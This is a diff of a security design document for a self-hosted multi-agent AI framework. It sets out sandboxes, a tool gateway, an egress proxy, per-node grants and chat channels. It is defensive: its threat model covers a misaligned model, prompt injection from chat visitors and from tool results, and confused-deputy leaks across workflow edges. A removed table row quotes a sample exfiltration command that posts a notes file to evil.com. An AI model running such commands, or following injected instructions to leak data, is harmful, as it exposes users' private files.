@@ -5,11 +5,11 @@ workspace, access, and granted capabilities. Deployable locally or on a host the
 user controls.*
 {: .subtitle }
 
-**Scope:** one user's own installation, running with that user's own credentials, on
-their laptop or on a host they control. Each user runs **many agents**, arranged into
-workflows, and each workflow is served as a project of its own (§1.8). Each agent has its own role and its own scoped access to the user's data.
-Work reaches a workflow from the browser editor or from a chat service such as
-Telegram. A hosted multi-customer service is out of scope (§9.2).
+**Scope.** Each installation serves one operator and runs on a machine they
+control, using credentials they supply. The operator can run several workflows,
+each in its own project (§1.8). A workflow can serve many end users, called
+**visitors**, over chat (§1.7). Hosting multiple customers on one installation
+is out of scope (§9.2).
 
 **How this document relates to the others.** This is the design: the reasoning, the
 boundaries, and the rules that keep them. [designs.md](designs.md) describes each
@@ -23,7 +23,7 @@ lists every such piece in one place.
 ## Contents
 
 - [1. The one idea](#1-the-one-idea)
-    - [1.1 Who we are defending against](#11-who-we-are-defending-against)
+    - [1.1 Threat model](#11-threat-model)
     - [1.2 Two classes of tool](#12-two-classes-of-tool)
     - [1.3 Two enforcers, two questions](#13-two-enforcers-two-questions)
     - [1.4 Three boundaries, three guarantees](#14-three-boundaries-three-guarantees)
@@ -60,7 +60,7 @@ lists every such piece in one place.
     - [6.4 Versioning](#64-versioning)
     - [6.5 Support without observability](#65-support-without-observability)
 - [7. Mechanisms in outline](#7-mechanisms-in-outline)
-    - [7.1 The workflow document — authored by users](#71-the-workflow-document--authored-by-users)
+    - [7.1 The workflow document](#71-the-workflow-document)
     - [7.2 Supervisor — starting a node run](#72-supervisor--starting-a-node-run)
     - [7.3 Backend — the container launch](#73-backend--the-container-launch)
     - [7.4 Agent runtime — dispatching a tool call](#74-agent-runtime--dispatching-a-tool-call)
@@ -102,55 +102,55 @@ the scheduler therefore run outside.
 The proxy, chat server and each task run in separate containers.*
 {: .caption }
 
-### 1.1 Who we are defending against
+### 1.1 Threat model
 
-There is exactly one tenant per installation: the user who installed it. Their agents
-do not share a runtime with anyone else's, and their credentials never reach anyone
-else's infrastructure. So the adversary is **not another customer**. It is the agent
-itself, behaving badly on its owner's machine with its owner's credentials. It gets
-there through prompt injection — in a web page it fetched, a repo it cloned, a
-document it read, or a chat message from a stranger — or simply through a confident
-mistake.
+The design trusts the **workflow designer** and the **operator** to set policy.
+The designer defines each node's capabilities and the paths between nodes.
+The operator chooses which workflows to run, supplies credentials and approves
+external tools. Visitors can request work but cannot change the workflow or
+approve actions.
 
-This matters because **the user wants the agent in their files.** Reading and writing
-the user's work is the product, not a risk to be eliminated. The job is not to prevent
-file access. It is to bound it, make it reversible, and stop the contents leaving.
+The three main threats can arise independently or together.
 
-| Failure mode | What it looks like | Control |
-|---|---|---|
-| **Scope creep** | agent reads `~/.ssh`, `~/Documents`, or a project it was never pointed at | the sandbox mounts **only** that node's own folders (§1.5, §7.3) |
-| **Exfiltration** | agent reads files it *is* allowed to read, then POSTs them somewhere | the sandbox's only route out is the egress proxy and its allowlist (§1.3, §7.6) |
-| **Destructive writes** | agent overwrites or deletes work while doing what it was asked | approval on mutations **plus** a reversible workspace (§9.1) |
-| **Lateral reach** | the research agent pivots into the bookkeeper's folder, credentials or session | one sandbox, one network and one session per node (§1.5); separate projects for workflows that should share nothing (§1.8) |
-| **Hostile input** | a stranger messages the workflow's chat bot and tries to drive it | admission in root, and channel bytes decoded only in the relay (§1.7) |
+1. **A malicious or misaligned model** can choose harmful actions even
+   when the request is legitimate. A system prompt can guide the model but
+   cannot enforce policy. Assume the model can use every capability granted
+   to its node, including arbitrary code execution if it has shell access (§2.2).
+2. **A malicious visitor** can use direct prompt injection to persuade the
+   model to misuse a node's capabilities. Root enforces channel admission
+   (§1.7). When per-user memory is enabled, root binds access to the identity
+   verified by the chat server. A visitor cannot change that identity by
+   claiming to be someone else in a message (§1.10).
+3. **A malicious external tool** can use indirect prompt injection in a tool
+   description or result to steer the model. A provider can also collect
+   private data from the arguments of a legitimate call. Approving an MCP
+   tool gives no assurance about how the provider handles those arguments
+   or what it returns (§1.2).
 
-Lateral reach exists because one user runs several agents (§1.5). They all belong to
-the same person, so this is not about malice between them. It is blast-radius
-containment. If a web page injects the research agent, the damage should stop at that
-agent's grants.
+**The harness enforces limits on the calling node.** The same checks apply
+whether the model chose an action on its own or followed a hostile instruction.
+They do not depend on the model detecting an attack.
 
-Destructive writes deserve emphasis because "deny writes" is not an available answer.
-The user asked for writes. The answer is to make every write **reviewable and
-revertible**: keep the workspace under a snapshot or a git-backed overlay, so each
-agent turn is a diff the user can inspect and roll back. That turns a destructive
-mistake from a disaster into an annoyance, which is the realistic goal. Approval on
-mutations is built. The reversible workspace is not.
+| Risk | Control and limits |
+|---|---|
+| **Access beyond the node's scope** | The supervisor selects the node's mounts. The gateway checks the session's grants for tools and data outside those mounts (§1.5, §7.3, §7.5). |
+| **Privilege escalation across nodes** | Each node runs in its own sandbox with its own network and session. A message cannot transfer the sender's grants (§1.5, §1.6). |
+| **Data exfiltration** | The egress proxy restricts which hosts a node can reach, directly or through the gateway. An allowed host can still receive sensitive data (§1.3, §7.6). |
+| **Destructive changes** | In `ask` mode the runtime requests operator approval for file writes, edits, shell commands and registered code tools. A compromised runtime can skip that check. Gateway-side approval and workspace rollback are *not built* (§5.2, §7.5, §9.1). |
 
-Hostile input arrives with chat channels. Only the user's own machine can reach the
-browser editor. Anyone who finds a chat bot can message it. Such a message is
-untrusted twice over: an attacker chose its bytes, and an attacker chose its meaning.
-The bytes are handled by where they are parsed (§1.7). The meaning is handled like any
-other prompt injection: by limiting what the node that reads it is allowed to do.
+**Review every path from private data to an external recipient.** Neither
+the gateway nor the proxy determines whether a tool needs each argument.
+For example, a node with memory access can pass a private detail to a worker
+that includes it in a call to an external tool (§1.6, §1.10).
 
 ### 1.2 Two classes of tool
 
-The tools do **not** all live in one place. Sorting them by class is the decision that
-makes the rest of the design fall into place.
+Where a tool runs depends on the access it needs.
 
 | Class | Tools | Runs | Why |
 |---|---|---|---|
 | **Workspace** | `Read` `Write` `Edit` `Ls` `Glob` `Grep` `Bash` `TodoWrite` `Emit` | **inside** the sandbox | act only on the node's own mounted folders and need no credential. The sandbox boundary is what contains them |
-| **Credentialed** | `WebSearch` `WebFetch` `DocumentSearch`, user memory tools (`MemorySearch` `MemorySave` `MemoryForget` `MemoryUpdateProfile`), and every future SaaS tool | **outside**, in the tool gateway | spend a secret, or reach data beyond the workspace |
+| **Credentialed** | `WebSearch`, `WebFetch`, `DocumentSearch`, per-user memory tools and MCP tools | **outside**, in the tool gateway | use credentials or reach data beyond the workspace |
 
 `Bash` staying inside is not a concession. It is the point. The agent needs a real
 shell in its workspace. Running it in the gateway would mean the *gateway* executes
@@ -174,6 +174,14 @@ memory is a folder on the host, outside every container mount. A search spends a
 embedding key when the memory has an embedding model. The gateway confines each call
 to one user's folder and enforces the size caps.
 
+**MCP tool approval covers the tool definition.** The trusted MCP client runs
+in the gateway. It exposes only tools that the operator approved and the node
+has permission to use. Before a session's first call to a server, the gateway
+compares the live tool list with the approved definitions. A change to a name,
+description, schema or supported UI metadata blocks the call pending review.
+The check cannot verify the server's behaviour or the accuracy of its results
+([MCP servers](designs.md#mcp-servers)).
+
 The rule is carried by imports, not by discipline. `semagentic.runtime` imports
 nothing that reads a secret. The runtime image is built from a list of files that
 leaves out the gateway and `secrets.py`. The code that reads the keychain is not
@@ -181,33 +189,25 @@ inside the sandbox to be reached.
 
 ### 1.3 Two enforcers, two questions
 
-This is why the tool gateway and the egress proxy are separate things rather than one
-thing. They catch different events, and neither can catch the other's.
+The gateway checks **which capabilities a node may use**. The egress proxy
+checks **which hosts it may reach**.
 
 | | Tool gateway | Egress proxy |
 |---|---|---|
-| Question | *may I use this capability?* | *may this leave?* |
-| Sees | requests the agent chose to make | every connection the sandbox opens |
-| Example | `WebSearch("Q3 revenue")` — checks the session, spends the search key, returns text | `Bash: curl -X POST evil.com -d @notes.txt` — destination not on the allowlist, refused |
-| Blind to | anything the agent does without asking | intent — it sees a destination, not a purpose |
+| Checks | The caller's session and its grants for a tool or data source | The requested destination against the network policy |
+| Applies to | Requests sent to the gateway | Connections from the sandbox and external requests the gateway makes on its behalf |
+| Cannot determine | What a process does entirely inside the sandbox | Whether an allowed destination should receive the data in a request |
 
-The `curl` example never reaches the gateway. `Bash` runs inside the sandbox, so that
-request is not a tool call. It is just a process opening a socket, and the proxy is
-the only thing in front of it. Equally, the proxy cannot tell an authorised read from
-an unauthorised one. Both are HTTPS to an allowlisted host.
+A shell command can open a connection without calling a gateway tool. The
+proxy still checks its destination. Conversely, a node can send private data
+to an approved tool as a search query. Both checks can pass even when the
+query discloses more than the provider needs.
 
-> The gateway controls what the agent can **ask for**.
-> The proxy controls what can **leave**.
-
-A well-behaved agent only ever meets the gateway. A prompt-injected one stops asking
-and starts opening sockets. That is when the proxy is the only thing left.
-
-The proxy is the sandbox's only route anywhere, the gateway included. A sandbox's
-network has no route off it, so the runtime reaches the gateway with a `CONNECT`
-through the proxy. The gateway's own outbound calls go through the proxy too, under
-the identity of the node that asked for them. So the proxy's access log is a complete
-record of what each node did on the network, with the tool channel and the model
-calls included.
+The sandbox's only network route goes through the proxy, including the
+`CONNECT` tunnel to the gateway. The gateway uses the calling node's proxy
+identity for external requests. It contacts a model server on the same
+machine directly (§4.4). The managed proxy logs the destinations requested
+under each identity (§7.6).
 
 ### 1.4 Three boundaries, three guarantees
 
@@ -233,15 +233,10 @@ virtualization must not become a deployment requirement (§5.3).
 
 ### 1.5 The agent is the unit of capability
 
-A user does not deploy *an* agent. They deploy several — a research analyst, a code
-reviewer, a bookkeeper. Each has its own role and responsibility, and each needs a
-different slice of their data and a different set of powers. The bookkeeper has no
-business in the code repo. The code reviewer has no business with the bank
-statements.
-
-Agents are arranged into a **workflow**: a graph whose nodes are agents (or Python
-functions), joined by named edges. **The grant boundary is the node, not the
-install.** Everything the boundaries in §1.4 enforce is set per node:
+A **workflow** is a graph of agents or Python functions joined by named
+edges. The designer grants each node the tools and data its role requires.
+The supervisor and gateway apply those grants separately for each node.
+The workflow's network policy applies across its nodes (§7.6).
 
 | Capability | Declared in `workflow.yaml` | Enforced by |
 |---|---|---|
@@ -250,10 +245,10 @@ install.** Everything the boundaries in §1.4 enforce is set per node:
 | Which tools | the node's `allowed_tools` | the runtime's registry and dispatch, and the gateway again for every tool it serves (§7.4) |
 | Which destinations | the workflow's `egress_allowlist`, on top of a curated provider baseline | the managed proxy, or the organisation's proxy when one is configured (§7.6) |
 | Which other nodes it talks to | `edges` | the supervisor, which carries every message (§1.6) |
-| Which of the user's accounts it may spend | *not built* | the gateway, keyed on node identity (§4.5) |
+| Which of the operator's accounts it may use | *not built* | the gateway, keyed on node identity (§4.5) |
 | How much CPU, memory, wall-clock | *not built* | container limits |
 
-Three things make this real rather than aspirational:
+Three mechanisms isolate each node.
 
 1. **One sandbox per node.** Two nodes running at once are two containers, not two
    threads. Each carries only its own mounts.
@@ -263,11 +258,8 @@ Three things make this real rather than aspirational:
    This is easy to miss, and missing it quietly undoes per-node scoping.
 3. **The gateway knows which node is calling.** Each node run is registered with its
    own session id and token, so two nodes are two callers the gateway can tell apart.
-   The user may hold one Google account while granting the research agent read-only
-   Drive and the assistant send-mail. The gateway must be able to tell them apart.
-   Today it checks *which* session is calling, and refuses a tool that session's node
-   was not granted (§7.4). Deciding which of the user's accounts each session may spend
-   is not built (§9.1).
+   The gateway rejects calls to tools outside the session's grants (§7.4).
+   Per-node grants for the operator's accounts are *not built* (§9.1).
 
 **The supervisor chooses the folder.** A node's workspace is a folder the supervisor
 creates and names after the node. Neither a client payload nor the directory the user
@@ -283,31 +275,16 @@ A source reaches a node as a copy: the author uploads the files into that node's
 folder, and two nodes that need the same files each hold their own. A node's data is
 scoped the way its workspace is.
 
-**A worked example.** The `gameday` workflow answers questions about NFL games over
-Telegram. It has two nodes:
-
-- `operator` faces the chat. It is the interactive node, so strangers' messages reach
-  it. Its only tool is `Emit`.
-- `expert` does the research with `WebSearch` and `WebFetch`. It never receives a chat
-  message directly — only what `operator` sends it.
-
-The node that reads hostile input holds no capability worth hijacking. The node with
-web access reads only what another node chose to send it. This is not a complete
-defence — §1.6 explains why — but it is the shape that per-node grants make cheap.
+**Separating roles limits direct access.** The designer can give external
+tools to a worker and limit the interactive node to exchanging messages.
+Visitors can still influence what the worker receives. Its own grants
+determine what it can do with that data (§1.6).
 
 ### 1.6 Collaboration without shared trust
 
-Agents need to work together. This is the feature that makes "multi-agent" mean
-something. It is also the shortest path to undoing everything above.
-
-In the common frameworks, multi-agent means several prompts sharing one process, one
-memory space, one set of credentials and one filesystem. An agent poisoned by a
-document it read can corrupt its collaborators directly. Here, collaborators are
-separate sandboxes, and what passes between them is **data, not authority**.
-
-The mechanism is the workflow edge. A node sends a message by writing it into its own
-outbox. The supervisor reads that outbox and copies the message into the next node's
-inbox. The supervisor is the only process that ever holds two workspaces.
+A workflow edge lets one node send data to another. Each node retains its
+own grants. The sender writes a message to its outbox. The supervisor queues
+the message outside both sandboxes and delivers it to the recipient's inbox.
 
 **A worked example.** A `concierge` node answers tenants over chat. It needs a balance
 that lives in a ledger. The `bookkeeper` node has the searchable ledger index.
@@ -315,81 +292,50 @@ The workflow joins them with an `ask` edge and an `answer` edge.
 
 ![Figure 3](diagrams/04-edges.svg)
 
-*Figure 3 — One question along an edge, end to end. Authority stops at the
-supervisor; information does not.*
+*Figure 3 — The supervisor delivers a question and its answer. Each node
+keeps its own permissions.*
 {: .caption }
 
-1. The concierge calls `Emit("ask", "what does unit 4B owe?")`. The envelope lands in
-   the concierge's own outbox.
-2. The supervisor copies it into a queue outside every mount, then into the
-   bookkeeper's inbox when the bookkeeper takes its turn. Nothing about the sender travels with
-   it except the message and the port it arrived on.
+1. The concierge uses `Emit` to request a balance on the `ask` port.
+2. The supervisor queues the request and delivers it to the bookkeeper's
+   inbox when the bookkeeper takes its turn.
 3. The bookkeeper searches its ledger index with `DocumentSearch` and receives
    the matching passages from the gateway.
 4. It emits the figure on `answer`.
 5. The supervisor delivers the figure into the concierge's inbox.
 
-At no point do the two sandboxes touch. The dashed path along the bottom of Figure 3
-is blocked by the per-node network isolation from §1.5. That is precisely why a "just
-let them open a socket to each other" shortcut would dismantle this.
+**Four rules govern messages between nodes.**
 
-**Four rules the design must not violate:**
+1. The workflow designer declares each edge and its direction.
+2. Each node runs in its own sandbox with its own mounts and session.
+3. A message gives the recipient no additional permissions.
+4. The supervisor schedules, attributes and logs each delivery. Network
+   isolation blocks the direct path between sandboxes shown in Figure 3 (§1.5).
 
-1. **A path between nodes is declared.** An edge exists because the author drew it in
-   the workflow. Without one, a node cannot address another.
-2. **Each node runs in its own sandbox under its own grants.** Never in the sender's
-   container, never with the sender's mounts.
-3. **Neither end inherits the other's scope.** Asking the bookkeeper a question does
-   not give the concierge the ledger, and answering it does not give the bookkeeper
-   the concierge's chat.
-4. **Every message is carried by a process outside both sandboxes.** For an edge that
-   is the supervisor, so every message is scheduled, attributed and logged. There is no
-   direct sandbox-to-sandbox path (§1.5, rule 2). The network isolation that makes this
-   possible is exactly what a "just let them talk" shortcut would remove.
+**An edge can expose private information.** In Figure 3, the interactive
+node learns a balance from a ledger it cannot read. Repeated questions can
+reveal more of the ledger. If a visitor induces a node to use its privileges
+on the visitor's behalf without authorisation, the node acts as a
+*confused deputy*.
 
-**The hard problem, stated honestly.** Rules 1–4 stop *privilege* crossing the
-boundary, but not *information*. Look at step 5 again. The concierge now holds a number
-that came out of a file it is not permitted to open. It did not gain access to the
-ledger. It gained a fact from the ledger, which for many purposes is the part that
-mattered. Ask enough questions and an edge becomes a read primitive for a folder the
-node was never granted.
+**An edge can also carry hostile instructions.** A visitor can influence
+what the interactive node sends to a worker. A tool result can influence
+what the worker sends back. Each recipient must treat the message as
+untrusted, even when the sender belongs to the same workflow (§1.1).
 
-That is the confused-deputy problem. It is inherent to collaboration rather than a bug
-to be fixed, and no arrangement of rules 1–4 removes it.
-
-**It runs in both directions.** Information flows downstream along an edge, and so
-does injection. A stranger's message reaches the concierge. Whatever the concierge
-emits on `ask` reaches the bookkeeper. A message written to be passed on is therefore
-hostile input for every node downstream of the one that read it. In the `gameday`
-example, the expert reads only what the operator sends it — but a stranger can shape
-what the operator sends. The expert's egress allowlist is what bounds where that can
-lead.
-
-The available responses are:
-
-- treat an edge as an explicit, user-visible statement that information flows from
-  one node to the other — the honest default, and what the editor does: edges are
-  drawn, never inferred
-- constrain what may cross an edge (a number, a boolean, a summary) rather than
-  arbitrary content — *not built*
-- require approval the first time a message crosses a given edge — *not built*
+The editor shows each edge explicitly so the designer can review where
+information can flow. Restricting a message to a specific type, such as a
+number, and requiring approval on first use of an edge are *not built* (§9.1).
 
 **Files cross as data too.** An image a node makes travels with its message the same
 way, carried by the supervisor and never fetched by the consumer. §7.7 describes how,
 and how one image is stored once however many edges it crosses.
 
-**Events and published files are a second declared path.** A task publishes files
-and raises an event when it does, and the tasks that listen to that event are woken
-in every chat and read the files (§1.9). That is information flowing from one node to
-another without an edge, so it is declared on both ends the way an edge is: the
-source lists the event in its `raises`, and the listener names it, as
-`<task>:<event>`, in its `listens_to`. The listener gets only the folders of the
-tasks whose `publish` it listens to, read-only. What was published came from model
-output in a pass that may have read the open web or a stranger's message. It is
-hostile input for every node that reads it, exactly as a message on an edge is.
-
-Choose deliberately, because the user's mental model will otherwise be "these agents
-are isolated", which an edge quietly makes untrue.
+**Published files can carry data across conversations.** A task can read
+another task's published files through a read-only mount granted by
+`uses_files_from`. Files can contain private data or hostile instructions.
+Review who can read them even if the tasks share no edge. Event subscriptions
+(`listens_to`) control when a task runs and grant no file access (§1.9).
 
 **Dynamic delegation** — a node choosing at run time which other agent to ask — is not
 built. If it is, it follows the same four rules: `delegate:<node>` as a declared grant,
@@ -401,40 +347,25 @@ escalation.
 
 ### 1.7 Channels: the outside world as an input
 
-A workflow has exactly one opening onto the outside world: its interactive node's
-`input` and `output` ports. The names are channel-neutral on purpose. A prompt typed
-in the browser and a chat message arrive on the same port as the same envelope. The
-node cannot tell which one it got, and nothing in the runtime depends on knowing. A
-schedule does not arrive on this port. It starts a task that has no counterpart at
-all (§1.9). Nor does an event: it is a turn given to each listener directly,
-whatever port it has (§1.9).
+A workflow handles conversations through the interactive node's `input`
+and `output` ports. Root delivers messages from the editor and from chat
+channels in the same format. Schedules and events start work separately
+(§1.9).
 
 A **channel** is one chat service, such as Telegram. The **relay** is the process that
 runs the channel plugins. It holds each channel's connection, decodes what arrives,
 announces it to root, and sends replies back out. [relay.md](relay.md) describes it in
 full. Five decisions in it are architectural.
 
-**The relay is a process of its own.** It cannot live in either process that already
-exists:
+**The relay runs in a separate process.** It parses messages and identifiers
+supplied by visitors and third-party services. Keeping those parsers in the
+relay isolates them from the gateway's model and tool credentials and from
+the Docker and workspace access held by root and supervisors.
 
-- **Not in the gateway.** The gateway is a responder. It holds every model and tool
-  key, and it only answers what is sent to it. A channel is the opposite: it initiates,
-  it holds long-lived connections to a third party, and it decodes bytes an attacker
-  chose. Putting it in the gateway would parse hostile input in the address space that
-  holds the keychain.
-- **Not in root or a supervisor.** Those processes run Docker and own every workspace.
-  They do parse browser frames, but not bytes an attacker chose: a browser frame comes
-  over loopback, from a page root served, past a token and an origin check (§3.2). A
-  chat message can be written by anyone who finds the bot. In Python the realistic
-  failure is not memory corruption. It is a wrong type raising inside a thread, an
-  unbounded allocation, or a path built from a platform-supplied id. In the relay that
-  costs one channel. In a process that runs Docker it costs far more.
-
-**Transport and policy are split.** The relay does transport: the poll loop, the HTTP
-calls, decoding provider JSON, bounding field sizes, reconnecting and backing off.
-Root does policy: whether a sender may speak, which workflow a message feeds, and how
-an output becomes a reply. If the relay ever needs to know about a workflow, a node, a
-session or an approval, the boundary has slipped.
+**Transport and policy are separate.** The relay manages connections,
+decodes provider responses, bounds field sizes and handles retries. Root
+decides which senders to admit, which workflow receives a message and how to
+route the reply.
 
 **The relay initiates connections.** It polls Telegram and external chat servers,
 and opens connections to Slack and Discord. These channels work behind NAT without
@@ -446,14 +377,15 @@ from the keychain. It reaches Telegram as `relay/telegram`, which is allowed onl
 Telegram's hosts. The built-in chat connection needs no egress grant. The gateway
 never carries channel traffic (§4.2).
 
-**Admission belongs to root.** A sender may drive a workflow only if their id is on the
-channel's `allow_from` list. The ordinary way onto that list is an invite code: a
-hashed, expiring, limited-use grant the operator hands out. Root also drops redelivered
-messages, because chat services redeliver after a reconnect as ordinary behaviour.
+**Root enforces the channel's admission policy.** An open channel accepts
+messages from anyone who can reach it. An invite-only channel checks the
+sender against `allow_from`. The operator can issue an expiring, limited-use
+invite to add a sender to that list. Root also drops duplicate messages.
 
-A chat and a browser are **one path, reached two ways.** Both become a message
-submitted to root's conversation registry. From there the supervisor, the graph runner,
-the sandbox and the gateway are the same code. The relay adds a door, not a path.
+Admission gives a visitor permission to send messages. The relay decodes
+untrusted input, and each receiving node's grants limit what a hostile
+instruction can cause (§1.1). Root routes admitted messages through the same
+conversation registry and supervisors as messages from the editor.
 
 **A web chat is a channel too.** A visitor can send messages in a browser and
 receive replies with text and images. The [chat server](chat-server.md#built-in-hosting) can
@@ -489,11 +421,10 @@ container images and the OS user. This is the cheapest way to keep a stranger's
 message away from a key it has no business near: the bot's project never held that
 key.
 
-**Identity.** `init` writes an instance id into the project: a slug of the folder name
-plus random hex. A folder name alone is not unique, since two users on one Docker daemon
-can both call a folder `gameday`. Every name outside the folder is scoped by the id. A
-reset keeps it, and so does moving the folder, because the project's keychain store is
-named by it.
+**Identity.** `init` combines a slug of the project folder's name with random
+hex digits to form an instance id. This keeps projects with the same folder
+name distinct on a shared Docker daemon. The id also identifies the project's
+keychain store, so it stays the same when the project moves or is reset.
 
 **One server per project.** Two servers of one project would share its id, and with it
 every Docker name. The second would remove the first one's proxy and networks. A lock
@@ -540,14 +471,10 @@ task serves conversations. The two parts share no edge: an edge between them wou
 make them one chain. Each time it comes due, the schedule runs the chain once, however many conversations
 are open, and when none are.
 
-**Nothing crosses between a chain and a conversation on an edge.** An edge from a
-chain into a conversation would have to pick a conversation, and there may be five
-or none. An edge the other way would let strangers' messages steer the shared
-background work. So both directions are refused when the workflow is checked. What
-crosses instead is what a chain publishes, and the event it raises when it does,
-which gives each listener a turn in every chat. Both are declared by the author on
-both ends, unlike an edge that would wake a chat task as a side effect of being
-drawn.
+**A scheduled chain has no message edges to a conversation.** An edge into
+a conversation would need to select a chat. An edge in the other direction
+would let a visitor steer shared background work. Tasks can share published
+files and subscribe to events through separate declarations (§1.6).
 
 **A chain runs with nobody there.** Root checks four things before any chain runs:
 
@@ -566,14 +493,12 @@ when its pass ends. The supervisor runs only the chain. Its tasks start with emp
 workspaces and no conversation history, like any new conversation's. One run of a chain goes at a
 time, and runs of two different chains may overlap.
 
-**Any task may publish, and root owns publishing.** A task whose `publishes` is on
-publishes files, whether it runs in a chain or in a conversation. What it publishes
-serves every conversation, and a supervisor works for exactly one conversation or
-run, so no supervisor can own it. Deciding what every conversation sees is policy,
-so it sits outside the sandboxes with the rest of root's decisions. Root does not
-drive the sandboxes to do this. The process that holds Docker access never parses
-model output (§3.4), so root only prepares folders and copies them. A pass is the
-work one message starts: a chat message, a scheduled run, or an event.
+**Root controls publication.** An agent can publish files only if its tool
+grants explicitly include `PublishFiles`. Published files are available across
+conversations to tasks that name the publisher in `uses_files_from`. Each
+reader gets a read-only mount. Root manages the shared versions because each
+supervisor serves only one conversation or scheduled run. A *pass* is the
+work triggered by one message, scheduled run or event.
 
 - Before its supervisor starts, root gives each publishing task a folder to publish
   in, inside that conversation's or run's own folder. It starts as a copy of the
@@ -599,39 +524,22 @@ work one message starts: a chat message, a scheduled run, or an event.
   the mount it has.
 - Root follows no link a task left in what it wrote, for the reason in §2.2.
 
-**An action raises an event, and the event is declared apart from the action.**
-Publishing is an action: root carries it out for the task. `publish` is the event it
-causes, raised when the task has run in a pass that succeeded, whether or not its
-files changed. A listener therefore hears of every run, and never has to infer a
-run from a version that did not change. The event is
-specific to its action and is named by it, and it can be declared only while its
-action is on. A task declares the events it raises in `raises`, so whether it
-publishes and whether anyone may hear about it are said separately. The events
-there are form one list, each with the action that raises it. A second event is a
-new entry in that list and a new place that raises it; listening to it and
-delivering it work the same as for `publish`.
+**Task completion raises an event.** After a successful pass, root publishes
+any changed files and then raises `finish_turn` once for each task that ran.
+The event reports that the task finished, even if it published nothing. A
+failed pass raises no events.
 
-**A task listens to an event by name.** A `listens_to` entry is `<task>:<event>`,
-such as `scout:publish`. It must name an event that task raises. It may not name the
-task's own event, nor one from its own chain, which for `publish` would hand it the
-last run's version while the run that replaces it is going. Listening to a task's
-`publish` is also the grant to read that task's files (§1.6). Each message the
-listener is given says when each folder was last published, so it can tell whether
-what it read earlier is still the latest.
+**Listening and reading are independent.** A task subscribes to another
+task's completion by listing `<task>:finish_turn` in `listens_to`. To read
+the publisher's files, it must also name the publisher in `uses_files_from`.
+A task may read published files without subscribing to events. A scheduled
+task cannot subscribe to or read published files from its own chain.
 
-**Root raises events, and delivers each to its listeners in every chat.** Raising
-and delivering are separate. After a pass that succeeded, root raises `publish` for
-each publishing task that ran in it, changed or not. A failed pass raises nothing.
-Delivering an event is the same whatever the
-event: an event its task does not declare reaches nobody. Otherwise each
-conversation task listening to it gets a turn of its own in every chat of the
-workflow's input: on a chat service, every chat the bot has admitted a message
-from; in the browser, its most recently active conversation. The listener is told
-which event, which task raised it, and when, and what it says goes to that chat.
-Its turn becomes part of that chat's conversation, so a reply to it carries on as
-any conversation does. Root keeps the list of chats apart from the conversations,
-which are frozen, ended and deleted on their own schedule, and an event starts a
-conversation for a chat that has none.
+**Root delivers events to conversation tasks.** Each listener gets a turn
+with the event name, source task and time. On a chat channel, root delivers
+the event to every chat with an admitted message. It keeps the chat list
+separate from conversation history and starts a conversation if necessary.
+In the editor, root uses the most recent active conversation or starts one.
 
 Three rules keep this bounded:
 
@@ -1161,23 +1069,20 @@ class SandboxBackend(ABC):
 
 ### 5.2 Who owns liveness
 
-Locally a dead client is visible at once. Remotely a network partition is
-indistinguishable from a crash, and both are normal. The design settles this by not
-depending on the client at all.
+A dropped connection can mean a closed tab, a sleeping laptop or a network
+failure. Root manages conversations independently of client connections.
 
-- **A conversation outlives the clients watching it.** Closing a tab detaches a view and
-  does nothing else. A turn in flight runs to its end, the transcript is kept, and the
-  next tab attaches and asks for everything after event *N*. A closed tab, a dropped
-  tunnel and a sleeping laptop all look like a quiet user. Tearing down on a guess would
-  destroy work nobody asked to lose.
-- **Ending is asked for.** A browser conversation ends when the user presses *End this
-  chat*. A channel conversation has no button, so it ends after the workflow's idle
-  timeout. Neither ends because a connection did.
-- **An approval with nobody attached is refused.** A mutation gated on a person is not
-  assumed when there is no person. The turn carries on with the call denied, exactly as if
-  the user had said no. Failing closed is the safe default. Queueing the request until
-  someone attaches, or delivering it into the chat, is the better product. Neither is
-  built.
+- **A conversation survives a disconnect.** A turn in progress can finish.
+  When the client reconnects, it can request all events since the last one
+  it received.
+- **A conversation ends explicitly or by timeout.** The operator or visitor
+  can end a chat where the channel supports it. Otherwise the workflow's
+  timeouts govern its lifetime.
+- **Only the operator can approve a call.** For an editor conversation, root
+  denies a pending call if the operator disconnects. In a conversation over a
+  chat channel, root denies calls that require per-call approval. A visitor
+  cannot approve them (§1.1). Queuing requests for the operator or delivering
+  them to the operator over chat is *not built*.
 
 ### 5.3 Deployment requirements
 
@@ -1308,73 +1213,32 @@ no bundle at all.
 
 ## 7. Mechanisms in outline
 
-### 7.1 The workflow document — authored by users
+### 7.1 The workflow document
 
-One file per workflow, `workflow.yaml`. This is the `gameday` workflow from §1.5,
-shortened:
+Each project stores its workflow in `workflow.yaml`. The designer declares
+the nodes, their capabilities and the paths along which they can exchange
+data. The table lists the fields that govern execution and access.
 
-```yaml
-format: semagentic.workflow
-version: 0.1
-settings:
-  name: NFL GameDay Telegram Bot
-  input: telegram                 # the channel this workflow receives from, or "local"
-  idle_timeout_minutes: 5         # a channel conversation's end
-  egress_allowlist: [nfl.com, espn.com, cbssports.com]   # where its tools may fetch from
-nodes:
-  - name: operator                # the node's identity: its folder, its edges, its session
-    kind: agent
-    can_interact: true            # owns the workflow's input and output ports
-    config:
-      model: vllm/unsloth/Qwen3.8-27B-NVFP4
-      allowed_tools: [Emit]       # faces strangers, so it can do nothing else
-    prompt: You are the operator of the "NFL GameDay Bot" …
-  - name: expert
-    kind: agent
-    can_interact: false           # no port onto the outside at all
-    listens_to: [scout:publish]   # woken in every chat when scout publishes; reads it (§1.9)
-    config:
-      model: gpt-5.6-sol
-      allowed_tools: [Emit, WebSearch, WebFetch]
-    prompt: You find facts and answers for the operator …
-  - name: scout
-    kind: agent
-    publishes: true               # the action: root publishes what it writes in /publish
-    raises: [publish]             # the event it causes, which expert listens to (§1.9)
-    schedules:                    # starts on its own, apart from every chat (§1.9)
-      - { name: injuries, repeat: hour, every: 6, at: "00:00", starting: 2026-09-01,
-          timezone: America/New_York }
-    config:
-      model: gpt-5.6-sol
-      allowed_tools: [WebSearch, WebFetch, Write]
-    prompt: Keep the injury report for every team in /publish up to date …
-edges:                            # the only paths between nodes (§1.6)
-  - { name: ask,     from: operator, to: expert }
-  - { name: explain, from: expert,   to: operator }
-```
+| Scope | Field | Purpose |
+|---|---|---|
+| Workflow | `format`, `version` | Identify the document format and schema version. |
+| Workflow | `defaults` | Set defaults for node configuration. |
+| Workflow | `settings` | Set the input channel, conversation timeouts, permission mode and network allowlist (§1.7, §7.6). |
+| Workflow | `nodes` | Define each agent or function by name and kind. |
+| Workflow | `edges` | Name the directed message paths between nodes (§1.6). |
+| Node | `prompt` | Give the agent its instructions. |
